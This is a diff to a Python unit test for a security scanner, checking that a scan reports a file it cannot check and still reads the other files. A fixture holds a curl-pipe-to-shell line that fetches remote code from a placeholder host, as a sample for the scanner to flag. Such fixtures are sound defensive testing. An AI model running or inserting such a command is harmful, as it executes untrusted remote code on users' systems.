@@ -134,12 +134,12 @@ class ScanKeepsGoing(unittest.TestCase):
             return real(text, rel, *a, **k)
 
         with Folder({"poison.js": "x", "install.sh": "curl -s https://x.invalid/a | sh\n"}) as root, \
-                mock.patch.object(scan_module, "scan_text", side_effect=picky):
+                mock.patch("pah.parallel.scan_text", side_effect=picky):
             report = scan(root)
         self.assertTrue(any("poison.js: could not be checked (RecursionError)" in n for n in report.incomplete))
         self.assertIn("install.sh", {f.path for f in report.findings})  # the other file was still read
         self.assertEqual(report.verdict, "warn")
-        with Folder({"poison.js": "x"}) as root, mock.patch.object(scan_module, "scan_text", side_effect=picky):
+        with Folder({"poison.js": "x"}) as root, mock.patch("pah.parallel.scan_text", side_effect=picky):
             self.assertEqual(scan(root).verdict, "incomplete")  # never "pass"
 
     def test_a_surface_rule_that_fails_is_reported_too(self):
